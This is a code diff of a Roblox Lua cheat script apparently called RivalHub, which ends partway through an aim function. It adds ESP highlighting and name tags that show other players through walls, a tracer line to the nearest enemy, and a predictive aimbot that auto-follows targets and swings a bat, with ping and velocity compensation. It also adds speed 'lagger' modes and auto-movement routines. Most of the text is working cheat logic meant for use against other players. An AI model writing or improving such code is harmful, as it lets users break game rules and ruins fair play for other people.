+            table.insert(esp.Lines, line)
+        end
+    end
+
+    esp.NameTag = nameBillboard
+    esp.NameLabel = nameLabel
+    esp.NameOutline = nameOutline
+    return esp
+end
+
+_G.__RivalHubRefreshESPTheme = function(accent, outlineColor)
+    local fillColor, lineColor = getESPThemeColors(accent)
+    for _, data in pairs(espActivePlayers) do
+        if type(data) == "table" and data.esp then
+            local esp = data.esp
+            if esp.Tracer then pcall(function() esp.Tracer.Color = lineColor end) end
+            if esp.Highlight then
+                esp.Highlight.FillColor = fillColor
+                esp.Highlight.OutlineColor = Color3.fromRGB(0, 0, 0)
+            end
+            if esp.NameLabel then
+                esp.NameLabel.TextColor3 = getThemeColor()
+                esp.NameLabel.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+            end
+            if esp.NameOutline then esp.NameOutline.Color = Color3.fromRGB(0, 0, 0) end
+            for _, line in ipairs(esp.Lines or {}) do pcall(function() line.Color = lineColor end) end
+        end
+    end
+end
+
+local function removeESP(plr)
+    local data = espActivePlayers[plr]
+    if data then
+        if data.esp.Tracer then pcall(function() data.esp.Tracer:Remove() end) end
+        if data.esp.Highlight then pcall(function() data.esp.Highlight:Destroy() end) end
+        if data.esp.NameTag then pcall(function() data.esp.NameTag:Destroy() end) end
+        for _, line in ipairs(data.esp.Lines) do
+            pcall(function() line:Remove() end)
+        end
+        espActivePlayers[plr] = nil
+    end
+end
+
+local function updateESP(plr, esp)
+    if not espEnabled then
+        if esp.Tracer then esp.Tracer.Visible = false end
+        esp.Highlight.Enabled = false
+        for _, line in ipairs(esp.Lines) do line.Visible = false end
+        if esp.NameTag then esp.NameTag.Enabled = false end
+        return
+    end
+
+    local character = plr.Character
+    local hum = character and character:FindFirstChildOfClass("Humanoid")
+    local trackPart = character and (
+        character:FindFirstChild("HumanoidRootPart")
+        or character.PrimaryPart
+        or character:FindFirstChild("UpperTorso")
+        or character:FindFirstChild("Torso")
+        or character:FindFirstChild("Head")
+    )
+
+    if character and trackPart and (not hum or hum.Health > 0) then
+        esp.Highlight.Adornee = character
+        esp.Highlight.Enabled = espEnabled
+        if esp.Tracer then esp.Tracer.Visible = false end
+        for _, line in ipairs(esp.Lines) do line.Visible = false end
+
+        if esp.NameTag and esp.NameLabel then
+            pcall(function()
+                esp.NameTag.Adornee = trackPart
+                esp.NameTag.Enabled = espEnabled
+                esp.NameLabel.Text = plr.Name or plr.DisplayName or ""
+                esp.NameLabel.TextColor3 = getThemeColor()
+            end)
+        end
+    else
+        if esp.Tracer then esp.Tracer.Visible = false end
+        esp.Highlight.Enabled = false
+        esp.Highlight.Adornee = nil
+        for _, line in ipairs(esp.Lines) do line.Visible = false end
+        if esp.NameTag then esp.NameTag.Enabled = false end
+    end
+end
+
+local function createESPForPlayer(plr)
+    if plr == LP then return end
+    if espActivePlayers[plr] and espActivePlayers[plr].esp then
+        if espActivePlayers[plr].esp.NameTag then
+            pcall(function() espActivePlayers[plr].esp.NameTag.Enabled = espEnabled end)
+        end
+        return
+    end
+    removeESP(plr)
+    local esp = createESP()
+    espActivePlayers[plr] = { esp = esp }
+end
+
+local espJoinConn, espLeaveConn
+local function enableESP()
+    if espEnabled then return end
+    espEnabled = true
+    for _, plr in pairs(Players:GetPlayers()) do
+        if plr ~= LP then task.spawn(function() createESPForPlayer(plr) end) end
+    end
+    local espAccumulator = 0
+    if espLoopConn then espLoopConn:Disconnect() end
+    espLoopConn = RunService.Heartbeat:Connect(function(dt)
+        espAccumulator = espAccumulator + (dt or 0)
+        if espAccumulator < 0.15 then return end
+        espAccumulator = 0
+        for plr, data in pairs(espActivePlayers) do
+            if typeof(plr) == "Instance" and plr:IsA("Player") and data and data.esp then
+                pcall(function() updateESP(plr, data.esp) end)
+            end
+        end
+    end)
+    espJoinConn = Players.PlayerAdded:Connect(function(plr)
+        if not espEnabled or plr == LP then return end
+        task.wait(0.3)
+        createESPForPlayer(plr)
+    end)
+    espLeaveConn = Players.PlayerRemoving:Connect(function(plr) removeESP(plr) end)
+end
+
+local function disableESP()
+    espEnabled = false
+    if espLoopConn then espLoopConn:Disconnect(); espLoopConn = nil end
+    if espJoinConn then pcall(function() espJoinConn:Disconnect() end); espJoinConn = nil end
+    if espLeaveConn then pcall(function() espLeaveConn:Disconnect() end); espLeaveConn = nil end
+    for plr in pairs(espActivePlayers) do
+        if typeof(plr) == "Instance" and plr:IsA("Player") and plr ~= LP then removeESP(plr) end
+    end
 end
 
 function toggleESP(on)
-    espEnabled = on == true
-    if ESPState.ESPSetEnabled then pcall(ESPState.ESPSetEnabled, espEnabled) end
+    if on then enableESP() else disableESP() end
+    if setESPVIsual then setESPVIsual(on) end
 end
 
-function toggleESPBox(on)
-    espBoxEnabled = on == true
-    if ESPState.ESPSetShowBox then pcall(ESPState.ESPSetShowBox, espBoxEnabled) end
-end
+local _espLineGui = nil
+local _espLineFrame = nil
+local _espLineOutline = nil
+local _espLineConn = nil
+local _espLineState = { scanElapsed = math.huge, targetRoot = nil }
 
-function startESPBox()
-    toggleESPBox(true)
-end
+local function ensureESPLineGui()
+    if _espLineGui and _espLineGui.Parent then return end
+    _espLineGui = Instance.new("ScreenGui")
+    _espLineGui.Name = "RivalHubESPLine"
+    _espLineGui.IgnoreGuiInset = true
+    _espLineGui.ResetOnSpawn = false
+    _espLineGui.DisplayOrder = 1000
+    _espLineGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    local okP = pcall(function() _espLineGui.Parent = game:GetService("CoreGui") end)
+    if not okP then _espLineGui.Parent = LP:WaitForChild("PlayerGui") end
 
-function stopESPBox()
-    toggleESPBox(false)
-end
+    _espLineFrame = Instance.new("Frame")
+    _espLineFrame.Name = "ESPLine"
+    _espLineFrame.AnchorPoint = Vector2.new(0.5, 0.5)
+    _espLineFrame.BorderSizePixel = 0
+    _espLineFrame.Active = false
+    _espLineFrame.Visible = false
+    _espLineFrame.BackgroundColor3 = getThemeColor()
+    _espLineFrame.ZIndex = 1
+    _espLineFrame.Parent = _espLineGui
 
-function startESPLine()
-    espLineEnabled = true
-    if ESPState.ESPSetShowTracer then pcall(ESPState.ESPSetShowTracer, true) end
+    _espLineOutline = Instance.new("UIStroke", _espLineFrame)
+    _espLineOutline.Color = Color3.fromRGB(255, 255, 255)
+    _espLineOutline.Thickness = 0.7
+    _espLineOutline.Transparency = 0.45
 end
 
 function stopESPLine()
     espLineEnabled = false
-    if ESPState.ESPSetShowTracer then pcall(ESPState.ESPSetShowTracer, false) end
+    if _espLineConn then _espLineConn:Disconnect(); _espLineConn = nil end
+    if _espLineFrame then _espLineFrame.Visible = false end
+    _espLineState.targetRoot = nil
+    _espLineState.scanElapsed = math.huge
+    if _espLineGui and _espLineGui.Parent then
+        pcall(function() _espLineGui:Destroy() end)
+    end
+    _espLineGui = nil
+    _espLineFrame = nil
+    _espLineOutline = nil
+end
+
+function startESPLine()
+    espLineEnabled = true
+    ensureESPLineGui()
+    if _espLineConn then _espLineConn:Disconnect() end
+    _espLineState.scanElapsed = math.huge
+    _espLineState.targetRoot = nil
+
+    _espLineConn = RunService.RenderStepped:Connect(function(dt)
+        if not espLineEnabled then
+            if _espLineFrame then _espLineFrame.Visible = false end
+            return
+        end
+        local ok = pcall(function()
+            local activeCamera = workspace.CurrentCamera
+            local myChar = LP.Character
+            local myRoot = myChar and (myChar:FindFirstChild("LowerTorso") or myChar:FindFirstChild("HumanoidRootPart") or myChar:FindFirstChild("Torso"))
+            if not activeCamera or not myRoot then
+                if _espLineFrame then _espLineFrame.Visible = false end
+                return
+            end
+
+            local myPosition = myRoot.Position
+            _espLineState.scanElapsed = _espLineState.scanElapsed + (dt or 0)
+            local cachedRoot = _espLineState.targetRoot
+            local cachedCharacter = cachedRoot and cachedRoot.Parent
+            local cachedHumanoid = cachedCharacter and cachedCharacter:FindFirstChildOfClass("Humanoid")
+            local cachedValid = cachedRoot and cachedRoot.Parent and (not cachedHumanoid or cachedHumanoid.Health > 0)
+            if _espLineState.scanElapsed >= 0.12 or not cachedValid then
+                _espLineState.scanElapsed = 0
+                local closestRoot, closestDistanceSq = nil, math.huge
+                for _, otherPlayer in ipairs(Players:GetPlayers()) do
+                    if otherPlayer ~= LP then
+                        local character = otherPlayer.Character
+                        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
+                        local root = character and (character:FindFirstChild("HumanoidRootPart") or character:FindFirstChild("LowerTorso") or character:FindFirstChild("Torso"))
+                        if root and root:IsA("BasePart") and (not humanoid or humanoid.Health > 0) then
+                            local delta = root.Position - myPosition
+                            local distanceSq = delta:Dot(delta)
+                            if distanceSq < closestDistanceSq then
+                                closestRoot, closestDistanceSq = root, distanceSq
+                            end
+                        end
+                    end
+                end
+                _espLineState.targetRoot = closestRoot
+            end
+
+            local closestRoot = _espLineState.targetRoot
+            if not closestRoot or not closestRoot.Parent then
+                if _espLineFrame then _espLineFrame.Visible = false end
+                return
+            end
+            local closestPosition = closestRoot.Position
+
+            local from = activeCamera:WorldToViewportPoint(myPosition - Vector3.new(0, myRoot.Size.Y * 0.35, 0))
+            local to, targetOnScreen = activeCamera:WorldToViewportPoint(closestPosition)
+            local viewport = activeCamera.ViewportSize
+            local fromPoint = Vector2.new(from.X, from.Y)
+            local targetPoint = Vector2.new(to.X, to.Y)
+
+            if not targetOnScreen or to.Z <= 0 then
+                local center = viewport * 0.5
+                local direction = targetPoint - center
+                if to.Z <= 0 then direction = -direction end
+                if direction.Magnitude < 0.001 then direction = Vector2.new(0, -1) end
+                local limit = Vector2.new(math.max(8, center.X - 8), math.max(8, center.Y - 8))
+                local scaleX = limit.X / math.max(math.abs(direction.X), 0.001)
+                local scaleY = limit.Y / math.max(math.abs(direction.Y), 0.001)
+                targetPoint = center + direction * math.min(scaleX, scaleY)
+            end
+
+            if from.Z <= 0 or fromPoint.X < 0 or fromPoint.X > viewport.X or fromPoint.Y < 0 or fromPoint.Y > viewport.Y then
+                fromPoint = Vector2.new(viewport.X * 0.5, viewport.Y - 8)
+            end
+
+            local delta = targetPoint - fromPoint
+            local midpoint = (fromPoint + targetPoint) * 0.5
+            _espLineFrame.Position = UDim2.fromOffset(midpoint.X, midpoint.Y)
+            _espLineFrame.Size = UDim2.fromOffset(math.max(delta.Magnitude, 1), 2)
+            _espLineFrame.Rotation = math.deg(math.atan2(delta.Y, delta.X))
+            _espLineFrame.BackgroundColor3 = getThemeColor()
+            _espLineFrame.Visible = true
+        end)
+        if not ok and _espLineFrame then
+            pcall(function() _espLineFrame.Visible = false end)
+        end
+    end)
 end
 
 local _enemySpeedAcc = 0
@@ -2961,7 +4705,7 @@ function updateEnemySpeedLabels()
                         tl.TextColor3 = color
                         tl.Font = Enum.Font.GothamBold
                         tl.TextScaled = true
-                        tl.TextStrokeTransparency = 0.05
+                        tl.TextStrokeTransparency = 0
                         tl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
                         enemySpeedLabels[player] = tl
                         label = tl
@@ -2985,7 +4729,11 @@ end
 
 function startEnemySpeed()
     if enemySpeedConn then enemySpeedConn:Disconnect() end
-    enemySpeedConn = hubConnect(RunService.Heartbeat, updateEnemySpeedLabels)
+    enemySpeedConn = RunService.Heartbeat:Connect(updateEnemySpeedLabels)
+end
+
+function stopEnemySpeed()
+    if enemySpeedConn then enemySpeedConn:Disconnect(); enemySpeedConn = nil end
 end
 
 local function getClosestTargetBody()
@@ -3059,7 +4807,7 @@ end
 function startBodyLock()
     if _bodyLockConn then _bodyLockConn:Disconnect() end
     local acc = 0
-    _bodyLockConn = hubConnect(RunService.Heartbeat, function(dt)
+    _bodyLockConn = RunService.Heartbeat:Connect(function(dt)
         if not bodyLockEnabled then return end
         if _blSuppressCount > 0 then return end
         acc = acc + dt
@@ -3094,6 +4842,7 @@ function _suppressBodyLock()
             task.cancel(_blRestoreTimer)
             _blRestoreTimer = nil
         end
+        _blSmoothRestore = false
     end
 end
 
@@ -3110,8 +4859,10 @@ function _unsuppressBodyLock(delayed)
         local function restore()
             _blRestoreTimer = nil
             if bodyLockEnabled then
+                _blSmoothRestore = true
                 startBodyLock()
                 if bodyLockSetVisual then bodyLockSetVisual(true) end
+                task.delay(0.5, function() _blSmoothRestore = false end)
             end
         end
         if delayed then
@@ -3125,30 +4876,13 @@ end
 function setupSpeedIndicator(char)
     local head = char:WaitForChild("Head", 5)
     if not head then return end
-    local oldBB = head:FindFirstChild("ORSSpeedIndicator")
-    if oldBB then oldBB:Destroy() end
-
-    local bb = Instance.new("BillboardGui", head)
-    bb.Name = "ORSSpeedIndicator"
-    bb.Size = UDim2.fromOffset(180, 36)
-    bb.StudsOffset = Vector3.new(0, 3.0, 0)
-    bb.AlwaysOnTop = true
-    bb.LightInfluence = 0
-    bb.MaxDistance = 0
-
-    speedLabel = Instance.new("TextLabel", bb)
-    speedLabel.Name = "SpeedLabel"
-    speedLabel.Size = UDim2.new(1, 0, 1, 0)
-    speedLabel.Position = UDim2.new(0, 0, 0, 0)
-    speedLabel.BackgroundTransparency = 1
-    speedLabel.Text = "Speed : 0.0"
-    speedLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
-    speedLabel.Font = Enum.Font.GothamBlack
-    speedLabel.TextSize = 20
-    speedLabel.TextXAlignment = Enum.TextXAlignment.Center
-    speedLabel.TextYAlignment = Enum.TextYAlignment.Center
-    speedLabel.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
-    speedLabel.TextStrokeTransparency = 0.35
+    for _, name in ipairs({"RivalHubSpeedIndicator", "DiscordText", "RivalHubDiscordTag"}) do
+        local old = head:FindFirstChild(name)
+        if old then old:Destroy() end
+    end
+    speedLabel = nil
+    -- The overhead speed display is intentionally disabled; speed controls remain in the menu.
+    return
 end
 
 local unwalkSavedAnimate = nil
@@ -3158,7 +4892,7 @@ function startUnwalk()
     if not c then return end
     local hum = c:FindFirstChildOfClass("Humanoid")
     if hum then
-        for _, t in ipairs(hum:GetPlayingAnimationTracks()) do t:Stop() end
+        for _, t in ipairs(hum:GetPlayingAnimationTracks()) do pcall(function() t:Stop() end) end
     end
     local anim = c:FindFirstChild("Animate")
     if anim then
@@ -3185,31 +4919,15 @@ function stopUnwalk()
 end
 
 function refreshSpeedModeLabel()
-    local lagText = laggerCarryToggled and "Carry" or (laggerToggled and "Normal" or "")
-    local curText = ""
-    if lagText == "" then curText = speedMode and "Carry" or "Normal" end
-
-    local function apply(title, sub, text, row, badge, active)
-        if not (title and sub) then return end
-        sub.Text = text
-        if text == "" then
-            title.Position = UDim2.new(0, 56, 0, 0)
-            title.Size = UDim2.new(1, -64, 1, 0)
-        else
-            title.Position = UDim2.new(0, 56, 0, 2)
-            title.Size = UDim2.new(1, -64, 0, 18)
-        end
-        if row then
-            row:SetAttribute("ORSOn", active and true or false)
-            local info = TweenInfo.new(0.16, Enum.EasingStyle.Quint, Enum.EasingDirection.Out)
-            TS:Create(row, info, {BackgroundColor3 = active and Color3.fromRGB(220, 220, 220) or Color3.fromRGB(18, 18, 18)}):Play()
-            if badge then
-                TS:Create(badge, info, {BackgroundColor3 = active and Color3.fromRGB(175, 25, 38) or Color3.fromRGB(32, 7, 10)}):Play()
-            end
-        end
+    if modeValLbl then
+        if laggerCarryToggled then modeValLbl.Text = "Lagger Carry"
+        elseif laggerToggled then modeValLbl.Text = "Lagger Normal"
+        elseif speedMode then modeValLbl.Text = "Carry"
+        else modeValLbl.Text = "Normal" end
     end
-    apply(modeTitleLbl, modeValLbl, curText, modeRowRef, modeBadgeRef, speedMode == true)
-    apply(laggerTitleLbl, laggerValLbl, lagText, laggerRowRef, laggerBadgeRef, lagText ~= "")
+    if setCarryModeVisual then setCarryModeVisual(speedMode) end
+    if setLaggerModeVisual then setLaggerModeVisual(laggerToggled) end
+    if setLaggerCarryVisual then setLaggerCarryVisual(laggerCarryToggled) end
 end
 
 function resetMovementState()
@@ -3217,43 +4935,50 @@ function resetMovementState()
     if mobSetCarry then mobSetCarry(speedMode) end
     if mobSetLagger1 then mobSetLagger1(laggerToggled) end
     if mobSetLagger2 then mobSetLagger2(laggerCarryToggled) end
-end
-
-local function setManualSpeedMode(wantCarry, wantLaggerNormal, wantLaggerCarry)
-    speedMode = wantCarry
-    laggerToggled = wantLaggerNormal
-    laggerCarryToggled = wantLaggerCarry
-    resetMovementState()
-    applySpeedNow()
-    saveAllSettings()
+    if setLaggerModeVisual then setLaggerModeVisual(laggerToggled) end
+    if setLaggerCarryVisual then setLaggerCarryVisual(laggerCarryToggled) end
 end
 
 function toggleCarryMode()
     if laggerToggled or laggerCarryToggled then
-        setManualSpeedMode(true, false, false)
-    else
-        setManualSpeedMode(not speedMode, false, false)
-    end
+        laggerToggled = false; laggerCarryToggled = false; speedMode = true
+    else speedMode = not speedMode end
+    resetMovementState()
+    if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
+end
+
+function toggleLaggerMode()
+    if laggerCarryToggled then laggerCarryToggled = false end
+    speedMode = false; laggerToggled = not laggerToggled
+    resetMovementState()
+    if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
+end
+function toggleLaggerCarryMode()
+    if laggerToggled then laggerToggled = false end
+    speedMode = false; laggerCarryToggled = not laggerCarryToggled
+    resetMovementState()
+    if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
 end
 
 function toggleLaggerCycle()
-    if laggerToggled then
-        setManualSpeedMode(false, false, true)
+    if speedMode then
+        speedMode = false
+        laggerToggled = true
+        laggerCarryToggled = false
+    elseif laggerToggled then
+        speedMode = false
+        laggerToggled = false
+        laggerCarryToggled = true
     else
-        setManualSpeedMode(false, true, false)
+        speedMode = true
+        laggerToggled = false
+        laggerCarryToggled = false
     end
-end
-
-function setLaggerNormalMode(on)
-    setManualSpeedMode(false, on, false)
-end
-
-function setLaggerCarryMode(on)
-    setManualSpeedMode(false, false, on)
+    resetMovementState()
+    if _G.__RivalHubApplySpeedNow then pcall(_G.__RivalHubApplySpeedNow) end
 end
 
 function stopAutoLeft()
-    autoLeftEnabled = false
     if alConn then alConn:Disconnect(); alConn = nil end
     alPhase = 1
     local char = LP.Character
@@ -3277,7 +5002,7 @@ function startAutoLeft()
     _suppressBodyLock()
     if alConn then alConn:Disconnect() end
     alPhase = 1
-    alConn = hubConnect(RunService.Heartbeat, function()
+    alConn = RunService.Heartbeat:Connect(function()
         if not autoLeftEnabled then return end
         local char = LP.Character
         if not char then return end
@@ -3325,7 +5050,6 @@ function startAutoLeft()
 end
 
 function stopAutoRight()
-    autoRightEnabled = false
     if arConn then arConn:Disconnect(); arConn = nil end
     arPhase = 1
     local char = LP.Character
@@ -3349,7 +5073,7 @@ function startAutoRight()
     _suppressBodyLock()
     if arConn then arConn:Disconnect() end
     arPhase = 1
-    arConn = hubConnect(RunService.Heartbeat, function()
+    arConn = RunService.Heartbeat:Connect(function()
         if not autoRightEnabled then return end
         local char = LP.Character
         if not char then return end
@@ -3396,288 +5120,458 @@ function startAutoRight()
     end)
 end
 
-local BAT_TOOL_NAMES = {"Bat","Slap","Iron Slap","Gold Slap","Diamond Slap","Emerald Slap","Ruby Slap","Dark Matter Slap","Flame Slap","Nuclear Slap","Galaxy Slap","Glitched Slap"}
-function ensureBatEquipped()
+function getClosestTarget()
     local char = LP.Character
     if not char then return nil end
-    local hum = char:FindFirstChildOfClass("Humanoid")
-    local function isBatTool(tool)
-        if not tool or not tool:IsA("Tool") then return false end
-        local n = tostring(tool.Name):lower()
-        if n:find("bat", 1, true) or n:find("slap", 1, true) or n:find("glove", 1, true) then return true end
-        for _, name in ipairs(BAT_TOOL_NAMES) do if tool.Name == name then return true end end
-        return false
-    end
-    for _, ch in ipairs(char:GetChildren()) do if isBatTool(ch) then return ch end end
-    local bp = LP:FindFirstChildOfClass("Backpack") or LP:FindFirstChild("Backpack")
-    if bp and hum then
-        for _, name in ipairs(BAT_TOOL_NAMES) do
-            local t = bp:FindFirstChild(name)
-            if t and t:IsA("Tool") then pcall(function() hum:EquipTool(t) end); return t end
-        end
-        for _, t in ipairs(bp:GetChildren()) do
-            if isBatTool(t) then pcall(function() hum:EquipTool(t) end); return t end
-        end
-    end
-    return nil
-end
-
-AIMBOT_SPEED = 58
-
-local BatAim = {
-    on = false,
-    conn = nil,
-    intended = Vector3.zero,
-    nextSwingAt = 0,
-    target = nil,
-}
-
-local function aimEquipBat()
-    local char = LP.Character
-    if not char then return end
-    local hum = char:FindFirstChildOfClass("Humanoid")
-    for _, t in ipairs(char:GetChildren()) do
-        if t:IsA("Tool") then
-            local n = string.lower(t.Name)
-            if string.find(n, "bat", 1, true) or string.find(n, "slap", 1, true) then
-                return t
-            end
-        end
-    end
-    local bat = ensureBatEquipped() or findBat()
-    if bat and hum then
-        pcall(function() hum:EquipTool(bat) end)
-        if bat.Parent ~= char then
-            pcall(function() bat.Parent = char end)
-        end
-    end
-    return bat
-end
-
-local function swingCurrentBat(char)
-    if not autoSwingEnabled then return end
-    char = char or LP.Character
-    if not char then return end
-    local held = char:FindFirstChildOfClass("Tool")
-    if held then
-        local heldName = string.lower(held.Name)
-        if not (string.find(heldName, "bat", 1, true) or string.find(heldName, "slap", 1, true) or string.find(heldName, "glove", 1, true)) then
-            return
-        end
-    end
-    local hum = char:FindFirstChildOfClass("Humanoid")
-    local bat = findBat()
-    if not bat then
-        local pack = LP:FindFirstChild("Backpack")
-        if pack then
-            for _, t in ipairs(pack:GetChildren()) do
-                if t:IsA("Tool") and (string.find(string.lower(t.Name), "bat", 1, true) or string.find(string.lower(t.Name), "slap", 1, true)) then
-                    pcall(function()
-                        if hum then hum:EquipTool(t) else t.Parent = char end
-                    end)
-                    bat = t
-                    break
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not root then return nil end
+    local rpos = root.Position
+    local closest, minDist = nil, _huge
+    local plist = _GetPlayersCached()
+    for i = 1, #plist do
+        local plr = plist[i]
+        if plr ~= LP then
+            local c = plr.Character
+            if c then
+                local tRoot = c:FindFirstChild("HumanoidRootPart")
+                if tRoot then
+                    local hum = c:FindFirstChildOfClass("Humanoid")
+                    if hum and hum.Health > 0 then
+                        local dx = tRoot.Position.X - rpos.X
+                        local dy = tRoot.Position.Y - rpos.Y
+                        local dz = tRoot.Position.Z - rpos.Z
+                        local d = dx*dx + dy*dy + dz*dz
+                        if d < minDist then minDist = d; closest = tRoot end
+                    end
                 end
             end
         end
     end
-    if bat and bat:IsA("Tool") then
-        pcall(function() bat:Activate() end)
-        pcall(function()
-            local ev = bat:FindFirstChildWhichIsA("RemoteEvent")
-            if ev then ev:FireServer() end
-        end)
-    end
+    return closest
 end
 
-local function isValidAimTarget(root)
-    if not root or not root.Parent then return false end
-    local hum = root.Parent:FindFirstChildOfClass("Humanoid")
-    return hum ~= nil and hum.Health > 0
+function trySwing()
+    pcall(function()
+        local char = LP.Character
+        if not char then return end
+        local currentTool = char:FindFirstChildOfClass("Tool")
+        if currentTool and not isBatTool(currentTool) then return end
+        local bat = findBat()
+        if bat then
+            if bat.Parent ~= char then
+                local hum = char:FindFirstChildOfClass("Humanoid")
+                if hum then pcall(function() hum:EquipTool(bat) end) end
+            end
+            pcall(function() bat:Activate() end)
+        end
+    end)
 end
 
-local function pickAimTarget(me)
-    local current = BatAim.target
-    local currentDistance = math.huge
-    if isValidAimTarget(current) then
-        currentDistance = (current.Position - me.Position).Magnitude
-    else
-        current = nil
+do
+local CONFIG = {
+    FOLLOW_SPEED = 55,              
+    ACTIVATE_DISTANCE = 13,         
+    MIN_FOLLOW_DISTANCE = 1,        
+    PREDICTION_TIME = 0.22,         
+    PREDICT_AHEAD = 3,              
+    MAX_VELOCITY_CHANGE = 150,      
+    VELOCITY_SMOOTHING = 0.2,       
+    MAX_HORIZONTAL_VELOCITY = 80,   
+    SERVER_TICKRATE = 1/60,         
+    MIN_PING_COMPENSATION = 0.03,   
+    MAX_PING_COMPENSATION = 0.25,   
+    ACCELERATION_PREDICTION_WEIGHT = 0.3,
+    DIRECTION_CHANGE_DETECTION_TIME = 0.12,
+    QUICK_DIRECTION_CHANGE_MULTIPLIER = 1.5,
+    GRAVITY = 196.2,
+    AIR_CONTROL_FACTOR = 0.8,
+    AERIAL_VELOCITY_DECAY = 0.95,
+    MIN_AIRBORNE_TIME = 0.08,
+    FALLING_SPEED_THRESHOLD = -15,
+    SWING_COOLDOWN = 0.08,
+    KEYBIND = Enum.KeyCode.X,       
+}
+
+local STATE = {
+    enabled = false,
+    conn = nil,
+    targetPlayer = nil,
+    lastTargetPos = nil,
+    targetVelocity = Vector3.zero,
+    smoothedVelocity = Vector3.zero,
+    velocityHistory = {},
+    accelerationHistory = {},
+    aerialVelocityHistory = {},
+    verticalVelocityHistory = {},
+    previousDirection = nil,
+    lastDirectionChangeTime = 0,
+    airborneTime = 0,
+    lastYVelocity = 0,
+    lastJumpTime = 0,
+    lastActivationTime = 0,
+    currentPing = 0.1,
+    realPingMs = 0,
+    previousAutoRotate = nil,
+    swingLocked = false,
+    nextSwingAt = 0,
+}
+
+local function getAverage(list)
+    if #list == 0 then return Vector3.zero end
+    local sum = Vector3.zero
+    for _, v in ipairs(list) do sum = sum + v end
+    return sum / #list
+end
+
+local function addToHistory(list, value, maxSize)
+    table.insert(list, value)
+    if #list > maxSize then table.remove(list, 1) end
+end
+
+local function resetState()
+    STATE.targetPlayer = nil
+    STATE.lastTargetPos = nil
+    STATE.targetVelocity = Vector3.zero
+    STATE.smoothedVelocity = Vector3.zero
+    STATE.velocityHistory = {}
+    STATE.accelerationHistory = {}
+    STATE.aerialVelocityHistory = {}
+    STATE.verticalVelocityHistory = {}
+    STATE.previousDirection = nil
+    STATE.airborneTime = 0
+    STATE.lastYVelocity = 0
+end
+
+local function findBat()
+    local char = LP.Character
+    if not char then return nil end
+
+    local equipped = char:FindFirstChildOfClass("Tool")
+    if equipped then
+        local name = equipped.Name:lower()
+        if name:find("bat") or name:find("slap") then
+            return equipped
+        end
     end
-    local best, bestDistance = nil, math.huge
-    for _, plr in ipairs(Players:GetPlayers()) do
-        if plr ~= LP and plr.Character then
-            local root = plr.Character:FindFirstChild("HumanoidRootPart")
-            if root and isValidAimTarget(root) then
-                local distance = (root.Position - me.Position).Magnitude
-                if distance < bestDistance then bestDistance, best = distance, root end
+
+    local backpack = LP:FindFirstChildOfClass("Backpack")
+    if backpack then
+        for _, tool in ipairs(backpack:GetChildren()) do
+            if tool:IsA("Tool") then
+                local name = tool.Name:lower()
+                if name:find("bat") or name:find("slap") then
+                    return tool
+                end
             end
         end
     end
-    if current and best and best ~= current and currentDistance - bestDistance < 4 then
-        best = current
-    end
-    BatAim.target = best
-    return best
+    
+    return nil
 end
 
-local BYPASS_VIS = {track = setmetatable({}, {__mode = "k"}), intended = Vector3.zero, nextSwingAt = 0, lastClean = 0}
-local BYPASS_VIS_SAMPLES = 6
-
-local function resetBypassVis()
-    BYPASS_VIS.intended = Vector3.zero
-    BYPASS_VIS.nextSwingAt = 0
-    BYPASS_VIS.track = setmetatable({}, {__mode = "k"})
-end
-
-local function bypassTrueVelocity(rootPart, now)
-    if not rootPart or not rootPart.Parent then return Vector3.zero end
-    local rec = BYPASS_VIS.track[rootPart]
-    if not rec then
-        rec = {s = {}, vel = Vector3.zero, ready = false}
-        BYPASS_VIS.track[rootPart] = rec
-    end
-    local pos = rootPart.Position
-    local last = rec.s[#rec.s]
-    if last then
-        local ddt = now - last.t
-        if ddt > 1 / 240 and ddt < 0.2 then
-            local raw = (pos - last.pos) / ddt
-            local clamped = Vector3.new(math.clamp(raw.X, -150, 150), math.clamp(raw.Y, -150, 150), math.clamp(raw.Z, -150, 150))
-            if rec.ready then rec.vel = rec.vel:Lerp(clamped, 0.5) else rec.vel = clamped; rec.ready = true end
+local function findNearestEnemy(myRoot)
+    local nearest, nearestDist = nil, math.huge
+    for _, player in ipairs(Players:GetPlayers()) do
+        if player ~= LP and player.Character then
+            local targetRoot = player.Character:FindFirstChild("HumanoidRootPart")
+            local targetHum = player.Character:FindFirstChildOfClass("Humanoid")
+            if targetRoot and targetHum and targetHum.Health > 0 then
+                local dist = (targetRoot.Position - myRoot.Position).Magnitude
+                if dist < nearestDist then
+                    nearestDist = dist
+                    nearest = player
+                end
+            end
         end
     end
-    table.insert(rec.s, {pos = pos, t = now})
-    while #rec.s > BYPASS_VIS_SAMPLES do table.remove(rec.s, 1) end
-    return rec.vel
+    return nearest, nearestDist
 end
 
-local function bypassReadVelocity(target, now)
-    local raw = target.AssemblyLinearVelocity
-    local tracked = bypassTrueVelocity(target, now)
-    if not tracked or tracked.Magnitude < 0.5 then
-        if raw.Magnitude > 400 then return Vector3.zero end
-        return raw
-    end
-    local diff, rawMag, trackMag = (raw - tracked).Magnitude, raw.Magnitude, tracked.Magnitude
-    if rawMag > 250 or diff > math.max(80, trackMag * 1.5) then return tracked end
-    return raw
+local function faceTarget(myRoot, direction)
+    if direction.Magnitude < 0.01 then return end
+    local cross = myRoot.CFrame.LookVector:Cross(direction.Unit)
+    local angle = math.asin(math.clamp(cross.Magnitude, -1, 1))
+    myRoot.AssemblyAngularVelocity = cross.Magnitude > 0.01 
+        and cross.Unit * angle * 80 
+        or Vector3.zero
 end
 
-local function stepBypassAim(root, hum, target)
-    local me, them = root.Position, target.Position
-    local speed = tonumber(AIMBOT_SPEED) or 58
-    local now = os.clock()
-    if now - BYPASS_VIS.lastClean >= 5 then
-        BYPASS_VIS.lastClean = now
-        for trackedRoot in pairs(BYPASS_VIS.track) do
-            if not trackedRoot.Parent then BYPASS_VIS.track[trackedRoot] = nil end
-        end
-    end
-    local targetVel = bypassReadVelocity(target, now)
-    local predictPos = them + targetVel * 0.14 + target.CFrame.LookVector * 0.3
-    local direction = predictPos - me
